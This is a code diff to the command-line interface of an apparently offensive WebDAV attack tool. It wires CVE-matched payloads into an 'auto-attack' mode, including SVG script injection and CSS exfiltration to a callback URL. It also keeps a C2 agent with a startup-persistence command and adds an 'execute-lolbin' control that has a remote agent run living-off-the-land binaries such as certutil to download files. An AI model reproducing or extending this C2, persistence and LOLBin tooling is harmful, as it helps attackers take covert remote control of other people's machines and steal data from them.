@@ -113,23 +113,11 @@ def auto_attack(args):
     tester = WebDAVSecurityTester(config)
 
     for cve in all_cves:
-        description = cve['cve']['descriptions'][0]['value']
-        payload_type = mapper.map(description)
-        if payload_type:
-            logger.info(f"Found matching payload type '{payload_type}' for CVE {cve['cve']['id']}")
-            # This is a simplified example. A real implementation would need to
-            # select a specific payload and parameters based on the CVE.
-            if payload_type == 'svg':
-                tester.run_test('svg', 'script_tag', params={'js_code': "alert('XSS');"})
-            elif payload_type == 'css':
-                tester.run_test('css', 'background_exfil', params={'callback_url': 'http://localhost:8000/callback'})
-            elif payload_type == 'url':
-                # The URL payload generator requires a C2 URL and decoy path, which are not
-                # available in this context. This highlights the need for more advanced
-                # payload parameter generation.
-                logger.warning("URL payload type not yet supported in auto-attack mode.")
-        else:
-            logger.warning(f"No matching payload generator for CVE {cve['cve']['id']}")
+        cve_id = cve['cve']['id']
+        logger.info(f"Attempting to run test for CVE: {cve_id}")
+        # Assuming a direct mapping from CVE ID to a test payload name.
+        # The WebDAVSecurityTester's run_test for 'cve' type handles the logic.
+        tester.run_test('cve', cve_id)
 
     report_file_path = tester.generate_report()
     if report_file_path:
@@ -212,12 +200,11 @@ def main():
     server_group.add_argument('--timeout', type=int, default=30, help='Request timeout in seconds.')
     server_group.add_argument('--no-verify-ssl', action='store_false', dest='verify_ssl', default=True, help='Disable SSL certificate verification.')
     execution_group = test_parser.add_mutually_exclusive_group(required=True)
-    execution_group.add_argument('--test', metavar='FILETYPE/PAYLOADNAME', help='Run a single test (e.g., svg/script_tag).')
+    execution_group.add_argument('--test', metavar='TYPE/NAME', help='Run a single test (e.g., svg/script_tag or cve/CVE-2017-7269).')
     execution_group.add_argument('--list-tests', action='store_true', help='List all available test types.')
     payload_params_group = test_parser.add_argument_group('Payload Parameters (for --test mode)')
-    payload_params_group.add_argument('--js-code', help="JavaScript code to embed in relevant SVG payloads.")
+    payload_params_group.add_argument('--js-code', help="JavaScript code for SVG payloads.")
     payload_params_group.add_argument('--callback-url', help="Callback URL for exfiltration payloads.")
-    payload_params_group.add_argument('--target-element', help="CSS selector for targeting elements in CSS payloads.")
     output_group = test_parser.add_argument_group('Output and Reporting')
     output_group.add_argument('--output-dir', default='./ewt_output', help="Main directory for tool output.")
     output_group.add_argument('--report-dir', help="Specific directory for Markdown reports.")
@@ -263,7 +250,6 @@ def main():
     agent_parser.add_argument("--port", type=int, default=8888, help="Port to run the agent on.")
     agent_parser.add_argument("--token", default="your-secret-token", help="Authentication token for the C2.")
     agent_parser.add_argument("--tls", action="store_true", help="Enable TLS for the C2 server.")
-    agent_parser.add_argument("--port", type=int, default=8888, help="Port to run the agent on.")
 
     # --- Persist Command ---
     persist_parser = subparsers.add_parser("persist", help="Add the agent to startup for persistence.")
@@ -274,13 +260,11 @@ def main():
     control_subparsers = control_parser.add_subparsers(dest="control_command", help="Control commands")
     control_subparsers.required = True
     shutdown_parser = control_subparsers.add_parser("shutdown", help="Shutdown the C2 agent.")
-    shutdown_parser.add_argument("--target", required=True, help="The base URL of the agent (e.g., https://127.0.0.1:8888).")
-    shutdown_parser.add_argument("--token", required=True, help="The C2 authentication token.")
-    migrate_parser = control_subparsers.add_parser("migrate", help="Migrate the C2 agent to a new address.")
-    migrate_parser.add_argument("--target", required=True, help="The base URL of the agent (e.g., https://127.0.0.1:8888).")
-    migrate_parser.add_argument("--token", required=True, help="The C2 authentication token.")
-    migrate_parser.add_argument("--new-host", required=True, help="The new host for the agent.")
-    migrate_parser.add_argument("--new-port", type=int, required=True, help="The new port for the agent.")
+    lolbin_parser = control_subparsers.add_parser("execute-lolbin", help="Execute a LOLBin command on the agent.")
+    lolbin_parser.add_argument("--lolbin", required=True, help="The name of the LOLBin recipe to use (e.g., certutil_download).")
+    lolbin_parser.add_argument("--params", required=True, help='JSON string of parameters for the LOLBin (e.g., \'{\"url\":\"http://example.com/file\",\"local_path\":\"C:\\\\temp\\\\file\"}\').')
+    control_parser.add_argument("--target", required=True, help="The base URL of the agent (e.g., https://127.0.0.1:8888).")
+    control_parser.add_argument("--token", required=True, help="The C2 authentication token.")
 
     # --- Auto-Attack Command ---
     auto_attack_parser = subparsers.add_parser("auto-attack", help="Automatically scan a target, find vulnerabilities, and generate payloads.")
@@ -324,9 +308,15 @@ def main():
         controller = C2Controller(args.target, args.token)
         if args.control_command == "shutdown":
             result = controller.shutdown()
-        if args.control_command == "migrate":
-            result = controller.migrate_c2(args.new_host, args.new_port)
             print(json.dumps(result, indent=4))
+        elif args.control_command == "execute-lolbin":
+            try:
+                params = json.loads(args.params)
+                result = controller.execute_lolbin(args.lolbin, params)
+                print(json.dumps(result, indent=4))
+            except json.JSONDecodeError:
+                logger.error("Invalid JSON format for --params argument.")
+                sys.exit(1)
         sys.exit(0)
 
     if args.command == "serve":
@@ -395,18 +385,14 @@ def main():
         if args.test:
             payload_params = {
                 'js_code': args.js_code,
-                'callback_url': args.callback_url,
-                'target_element': args.target_element,
-                'target_input_selector': args.target_element
+                'callback_url': args.callback_url
             }
-            # Filter out None values
             payload_params = {k: v for k, v in payload_params.items() if v is not None}
             
             try:
                 file_type, payload_name = args.test.split('/', 1)
                 logger.info(f"Running single test: FileType='{file_type}', PayloadName='{payload_name}', Params={payload_params}")
-                remote_dir = f"ewt_single_test_{file_type}_{payload_name}_{int(time.time())}"
-                tester.run_test(file_type, payload_name, params=payload_params, remote_target_dir=remote_dir)
+                tester.run_test(file_type, payload_name, params=payload_params)
             except ValueError:
                 logger.error(f"Invalid format for --test argument: '{args.test}'. Must be 'filetype/payloadname'.")
                 sys.exit(1)
